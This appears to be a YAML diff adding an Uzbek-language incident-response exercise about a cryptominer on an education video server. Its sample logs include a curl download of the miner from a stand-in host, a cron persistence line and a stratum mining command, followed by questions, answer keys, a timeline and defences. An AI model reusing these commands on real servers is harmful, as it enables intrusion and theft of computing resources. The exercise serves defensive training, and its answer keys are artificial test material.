@@ -1,0 +1,236 @@
+slug: sekin-server
+title: "Sekin server"
+organisation: "Navoiy Masofaviy Ta'lim markazi (edunavoiy.example)"
+difficulty: medium
+estimatedMinutes: 16
+summary: "O‘quv video serveri kechadan beri keskin sekinlashib qolgan va CPU yuklamasi 98% ga chiqqan. Noma'lum jarayon, rejalashtirilgan vazifa va tashqi ulanishni toping."
+briefing: "O‘quvchilar dars videolari sekin ochilayotganidan shikoyat qilishdi. Tizim ma'muri serverdan jarayonlar ro‘yxati, cron vazifalari, faol tarmoq ulanishlari va CPU yuklama jurnalini olib sizga topshirdi. Serverni nima band qilayotganini va qayta yoqilganda ham qanday tirilib ketayotganini aniqlang."
+skills:
+  - "Linux jarayonlar jadvalini tahlil qilish"
+  - "Cron orqali o‘rnashib qolishni topish"
+  - "Tashqi mayning ulanishini aniqlash"
+files:
+  - id: jarayonlar
+    name: "jarayonlar.txt"
+    kind: process
+    summary: "Linux serveridagi faol jarayonlar (ps aux chiqishi)."
+    lines:
+      - "USER       PID  %CPU %MEM COMMAND"
+      - "root         1   0.0  0.2 /sbin/init"
+      - "root       214   0.1  0.3 /lib/systemd/systemd-journald"
+      - "root       388   0.0  0.1 /usr/sbin/cron -f"
+      - "root       512   0.0  0.2 /usr/sbin/sshd -D"
+      - "www-data   640   0.8  1.4 nginx: master process /usr/sbin/nginx"
+      - "www-data   641   1.2  1.8 nginx: worker process"
+      - "www-data   642   1.1  1.7 nginx: worker process"
+      - "postgres   790   0.6  4.2 /usr/lib/postgresql/16/bin/postgres -D /var/lib/postgresql"
+      - "postgres   794   0.2  1.1 postgres: checkpointer"
+      - "postgres   795   0.1  0.9 postgres: walwriter"
+      - "redis      845   0.3  0.8 /usr/bin/redis-server 127.0.0.1:6379"
+      - "video_svc 1012   2.4  5.6 /usr/bin/node /srv/video-app/server.js"
+      - "video_svc 1040   0.4  0.6 /usr/bin/ffmpeg -version"
+      - "www-data  4821  91.4  6.8 /tmp/.cache/kworker-sync -o stratum+tcp://pool.hisob-markaz.example:3333 -u wallet_99x"
+      - "root      1180   0.1  0.4 /usr/bin/rsyslogd -n"
+      - "root      1290   0.0  0.2 /usr/sbin/ntpd -p /var/run/ntpd.pid"
+      - "monitor   1420   0.3  0.7 /usr/local/bin/node_exporter"
+      - "admin_it  2104   0.0  0.3 sshd: admin_it@pts/0"
+      - "admin_it  2105   0.0  0.2 -bash"
+
+  - id: cron-vazifalar
+    name: "rejalashtirilgan-vazifalar.txt"
+    kind: config
+    summary: "Tizim va foydalanuvchilarning cron rejalashtirilgan vazifalari."
+    lines:
+      - "# /etc/crontab — tizim rejalari"
+      - "17 *    * * *   root    run-parts /etc/cron.hourly"
+      - "25 3    * * *   root    /usr/local/sbin/logrotate-clean.sh"
+      - "0  4    * * *   postgres /usr/local/sbin/pg-backup.sh"
+      - "30 2    * * 0   root    /usr/local/sbin/cert-renew.sh"
+      - "0  *    * * *   monitor /usr/local/bin/check-disk.sh"
+      - "# /var/spool/cron/crontabs/video_svc"
+      - "15 1    * * *   video_svc /srv/video-app/clean-temp.sh"
+      - "# /var/spool/cron/crontabs/www-data"
+      - "*/5 *   * * *   www-data /bin/sh -c 'pgrep -f kworker-sync || /tmp/.cache/kworker-sync -o stratum+tcp://pool.hisob-markaz.example:3333 -u wallet_99x >/dev/null 2>&1 &'"
+      - "# /etc/cron.d/apt-check"
+      - "10 6    * * *   root    /usr/lib/apt/apt.systemd.daily"
+      - "# Eslatma: www-data foydalanuvchisi uchun hech qanday rasmiy cron vazifa bo‘lmasligi kerak."
+
+  - id: tarmoq-ulanishlar
+    name: "tarmoq-ulanishlar.log"
+    kind: network
+    summary: "Serverning faol TCP ulanishlari (ss -tunap natijasi)."
+    lines:
+      - "PROTO LOCAL               REMOTE                    STATE       PID/PROC"
+      - "TCP   0.0.0.0:80          0.0.0.0:*                 LISTEN      640/nginx"
+      - "TCP   0.0.0.0:443         0.0.0.0:*                 LISTEN      640/nginx"
+      - "TCP   127.0.0.1:5432      0.0.0.0:*                 LISTEN      790/postgres"
+      - "TCP   127.0.0.1:6379      0.0.0.0:*                 LISTEN      845/redis-server"
+      - "TCP   10.40.1.15:22       10.40.0.5:51204           ESTABLISHED 2104/sshd"
+      - "TCP   10.40.1.15:443      192.0.2.15:54110          ESTABLISHED 641/nginx"
+      - "TCP   10.40.1.15:443      192.0.2.28:61202          ESTABLISHED 642/nginx"
+      - "TCP   10.40.1.15:443      203.0.113.14:49812        ESTABLISHED 641/nginx"
+      - "TCP   10.40.1.15:443      198.51.100.31:55210       ESTABLISHED 642/nginx"
+      - "TCP   10.40.1.15:58112    203.0.113.61:3333         ESTABLISHED 4821/kworker-sync"
+      - "TCP   10.40.1.15:9100     10.40.0.10:44218          ESTABLISHED 1420/node_exporter"
+      - "TCP   10.40.1.15:443      192.0.2.72:50311          ESTABLISHED 641/nginx"
+      - "TCP   10.40.1.15:443      192.0.2.90:52804          ESTABLISHED 642/nginx"
+      - "TCP   10.40.1.15:443      198.51.100.64:48920       ESTABLISHED 641/nginx"
+
+  - id: server-yuklama
+    name: "server-yuklama.log"
+    kind: log
+    summary: "Serverning oxirgi 24 soatlik CPU va fayl hodisalari jurnali."
+    lines:
+      - "2026-11-29 21:00:00 metric: cpu_avg=12% mem=34% net_out=1.2MB/s"
+      - "2026-11-29 22:00:00 metric: cpu_avg=10% mem=33% net_out=0.9MB/s"
+      - "2026-11-29 23:00:00 metric: cpu_avg=8% mem=32% net_out=0.5MB/s"
+      - "2026-11-29 23:40:12 nginx: 198.51.100.55 POST /admin/plugin-upload status=200 user=www-data"
+      - "2026-11-29 23:41:05 audit: EXEC user=www-data cmd='curl -s http://dl-bin.example/kworker-sync -o /tmp/.cache/kworker-sync'"
+      - "2026-11-29 23:41:18 audit: CHMOD path=/tmp/.cache/kworker-sync mode=0755"
+      - "2026-11-29 23:41:22 audit: CRONTAB_WRITE user=www-data"
+      - "2026-11-29 23:42:00 metric: cpu_avg=96% mem=41% net_out=0.6MB/s"
+      - "2026-11-30 00:00:00 metric: cpu_avg=97% mem=41% net_out=0.6MB/s"
+      - "2026-11-30 02:00:00 metric: cpu_avg=98% mem=42% net_out=0.6MB/s"
+      - "2026-11-30 04:00:00 metric: cpu_avg=98% mem=42% net_out=0.6MB/s"
+      - "2026-11-30 06:00:00 metric: cpu_avg=97% mem=42% net_out=0.6MB/s"
+      - "2026-11-30 08:00:00 metric: cpu_avg=98% mem=45% net_out=2.1MB/s"
+      - "2026-11-30 08:30:00 admin_it: tried 'kill -9' on old PID, process reappeared within 5 minutes"
+
+questions:
+  - id: q1
+    prompt: "CPU resursining 91.4% qismini band qilib turgan zararli jarayonning PID raqami qaysi?"
+    kind: text
+    placeholder: "Masalan: 1234"
+    answers: ["4821"]
+    evidenceBacked: true
+    sourceFileId: jarayonlar
+    nudge: "jarayonlar.txt faylida %CPU ustuni 91.4 bo‘lgan qatordagi PID raqamiga qarang."
+    hints:
+      - "jarayonlar.txt da deyarli hamma jarayon 0–2% CPU ishlatyapti, faqat bittasi 91.4%."
+      - "www-data foydalanuvchisidagi 4 xonali PID raqamini yozing."
+    explain: "To‘g‘ri! PID 4821 (kworker-sync) server protsessorini deyarli to‘liq egallab olgan."
+
+  - id: q2
+    prompt: "Zararli fayl serverning qaysi to‘liq yo‘lida (path) saqlangan?"
+    kind: text
+    placeholder: "Masalan: /tmp/..."
+    answers: ["/tmp/.cache/kworker-sync"]
+    evidenceBacked: true
+    sourceFileId: jarayonlar
+    nudge: "jarayonlar.txt da 4821 PID ning COMMAND ustunidagi fayl yo‘lini to‘liq ko‘chiring."
+    hints:
+      - "Fayl /tmp/ ichidagi nuqta bilan boshlanadigan yashirin papkada turibdi."
+      - "/tmp/.cache/kworker-sync deb yozing."
+    explain: "To‘g‘ri! Hujumchi uni yadro jarayoni nomiga (kworker) o‘xshatib /tmp/.cache/ ichiga yashirgan."
+
+  - id: q3
+    prompt: "Mayner jarayoni qaysi foydalanuvchi nomi ostida ishlamoqda?"
+    kind: text
+    placeholder: "Masalan: root"
+    answers: ["www-data"]
+    evidenceBacked: true
+    sourceFileId: jarayonlar
+    nudge: "jarayonlar.txt da 4821 qatorining eng chap ustuniga (USER) qarang."
+    hints:
+      - "Bu veb-server (nginx) ishlatadigan foydalanuvchi hisobi."
+      - "www-data deb yozing."
+    explain: "To‘g‘ri! Hujum veb-ilova plagin yuklash qismidan kirgani uchun jarayon www-data huquqi bilan ishlagan."
+
+  - id: q4
+    prompt: "PID 4821 qaysi tashqi IP va portga (IP:port) ulangan?"
+    kind: text
+    placeholder: "Masalan: 203.0.113.1:3333"
+    answers: ["203.0.113.61:3333", "203.0.113.61"]
+    evidenceBacked: true
+    sourceFileId: tarmoq-ulanishlar
+    nudge: "tarmoq-ulanishlar.log faylida 4821/kworker-sync qatoridagi REMOTE ustunini o‘qing."
+    hints:
+      - "3333-port kriptovalyuta mayning pullari (stratum) uchun tez-tez ishlatiladi."
+      - "203.0.113.61:3333 deb yozing."
+    explain: "To‘g‘ri! Jarayon 203.0.113.61:3333 (pool.hisob-markaz.example) mayning puliga doimiy ulangan."
+
+  - id: q5
+    prompt: "Admin jarayonni kill -9 bilan o‘chirsa ham, u nega har 5 daqiqada qayta ishga tushib ketgan?"
+    kind: choice
+    options:
+      - "www-data crontab jadvalida har 5 daqiqada tekshirib qayta yoquvchi vazifa bor"
+      - "Nginx har 5 daqiqada barcha /tmp fayllarni ishga tushiradi"
+      - "PostgreSQL bazasi jarayonni avtomatik tiklaydi"
+      - "Server har 5 daqiqada o‘zi qayta yuklanmoqda"
+    answers: ["www-data crontab jadvalida har 5 daqiqada tekshirib qayta yoquvchi vazifa bor"]
+    evidenceBacked: false
+    sourceFileId: cron-vazifalar
+    nudge: "rejalashtirilgan-vazifalar.txt faylida */5 * * * * qatorini o‘qing."
+    hints:
+      - "pgrep -f kworker-sync || ... buyrug‘i jarayon yo‘q bo‘lsa uni yana ishga tushiradi."
+      - "*/5 degani har 5 daqiqada demakdir."
+    explain: "To‘g‘ri! Crontab ichidagi */5 vazifasi jarayon to‘xtasa uni 5 daqiqa ichida qayta tiriltirib turgan."
+
+  - id: q6
+    prompt: "Zararli fayl serverga qaysi tashqi IP dan va qaysi veb-yo‘l orqali kirib kelgan? Avval hujumchi IP manzilini yozing."
+    kind: text
+    placeholder: "Masalan: 198.51.100.1"
+    answers: ["198.51.100.55"]
+    evidenceBacked: true
+    sourceFileId: server-yuklama
+    nudge: "server-yuklama.log faylida 23:40:12 dagi POST /admin/plugin-upload qatoriga qarang."
+    hints:
+      - "CPU yuklamasi 96% ga sakrashidan 2 daqiqa oldingi yozuvlarni tekshiring."
+      - "198.51.100.55 manzili plagin yuklash orqali buyruq bajargan."
+    explain: "To‘g‘ri! 198.51.100.55 manzili 23:40:12 da /admin/plugin-upload zaifligi orqali maynerni yuklab olgan."
+
+  - id: q7
+    prompt: "Maynerni serverdan butunlay tozalash uchun eng to‘g‘ri ketma-ketlik qaysi?"
+    kind: choice
+    options:
+      - "Avval www-data crontab yozuvini o‘chirish, keyin jarayonni to‘xtatish, /tmp/.cache/kworker-sync faylini o‘chirish va /admin/plugin-upload zaifligini yopish"
+      - "Faqat kill -9 4821 buyrug‘ini berish kifoya"
+      - "Faqat serverni qayta yoqish (reboot)"
+      - "Nginx serverini butunlay o‘chirib tashlash"
+    answers: ["Avval www-data crontab yozuvini o‘chirish, keyin jarayonni to‘xtatish, /tmp/.cache/kworker-sync faylini o‘chirish va /admin/plugin-upload zaifligini yopish"]
+    evidenceBacked: false
+    sourceFileId: cron-vazifalar
+    nudge: "Agar crontab va veb-zaiflik qolsa, jarayon yana qaytib keladi."
+    hints:
+      - "O‘rnashib qolish (cron), ishlayotgan jarayon, diskdagi fayl va kirish teshigi — to‘rttasini ham yopish kerak."
+      - "Birinchi variant hamma to‘rt bosqichni qamrab oladi."
+    explain: "To‘g‘ri! O‘rnashib qolish mexanizmi va boshlang‘ich zaiflik yopilmasa, tozalash foyda bermaydi."
+
+timeline:
+  - id: ss-1
+    order: 1
+    time: "29-noyabr 23:40"
+    title: "Plagin yuklash orqali tizimga kirildi"
+    detail: "198.51.100.55 manzili /admin/plugin-upload orqali www-data huquqida buyruq bajardi."
+  - id: ss-2
+    order: 2
+    time: "29-noyabr 23:41"
+    title: "Mayner yuklanib bajariluvchi qilindi"
+    detail: "dl-bin.example dan /tmp/.cache/kworker-sync yuklab olinib chmod 0755 berildi."
+  - id: ss-3
+    order: 3
+    time: "29-noyabr 23:41"
+    title: "Har 5 daqiqalik cron vazifa qo‘shildi"
+    detail: "www-data crontab jadvaliga jarayonni qayta ishga tushiruvchi qator yozildi."
+  - id: ss-4
+    order: 4
+    time: "29-noyabr 23:42"
+    title: "CPU yuklamasi 96–98% ga chiqdi"
+    detail: "kworker-sync 203.0.113.61:3333 mayning puliga ulanib server resursini egalladi."
+  - id: ss-5
+    order: 5
+    time: "30-noyabr 08:30"
+    title: "Jarayon o‘chirilganda ham qayta tirildi"
+    detail: "Ma'mur kill -9 qilganidan 5 daqiqa o‘tib cron vazifa maynerni qayta ishga tushirdi."
+
+report:
+  summary: "198.51.100.55 manzili /admin/plugin-upload nuqtasidagi zaiflikdan foydalanib www-data huquqida /tmp/.cache/kworker-sync kriptomaynerini yuklagan. Jarayon o‘chib ketmasligi uchun www-data crontab jadvaliga har 5 daqiqalik tiklovchi vazifa yozilgan va 203.0.113.61:3333 (stratum) manziliga ulanib CPU ning 91.4% ini band qilgan."
+  defenses:
+    - "/admin/plugin-upload nuqtasini zudlik bilan yangilang va faqat imzolangan paketlarga ruxsat bering."
+    - "/tmp bo‘limini noexec bayrog‘i bilan ulang, shunda u yerdan dastur ishga tushmaydi."
+    - "www-data kabi xizmat hisoblariga crontab yaratishni taqiqlang va chiqish firewall qoidalarini cheklang."
+    - "CPU yuklamasi va yangi crontab o‘zgarishlari uchun avtomatik ogohlantirish o‘rnating."
+  lessonIds:
+    - log-oqish
+    - fayllarni-qidirish
+    - soc-nima
